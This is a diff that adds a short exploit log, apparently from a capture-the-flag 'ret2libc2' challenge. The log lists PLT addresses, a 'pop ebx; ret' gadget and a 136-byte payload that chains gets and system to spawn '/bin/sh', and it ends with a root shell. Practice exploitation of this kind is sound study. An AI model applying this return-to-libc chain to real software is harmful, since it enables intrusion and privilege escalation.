@@ -1,0 +1,11 @@
+[*] Loading gadgets for '/work/challenges/ret2libc2/ret2libc2'
+[*] gets@plt = 0x8048460, system@plt = 0x8048490, buf2 = 0x804a080
+[*] 用来顶掉 gets 参数的 gadget：pop ebx; ret @ 0x804843d
+[*] payload 长度 136 字节；随后再把 "/bin/sh" 喂给链上的 gets
+[x] Starting local process '/work/challenges/ret2libc2/ret2libc2'
+[+] Starting local process '/work/challenges/ret2libc2/ret2libc2': pid 8
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/work/challenges/ret2libc2/ret2libc2' (pid 8)
+[✓] shell 取证成功
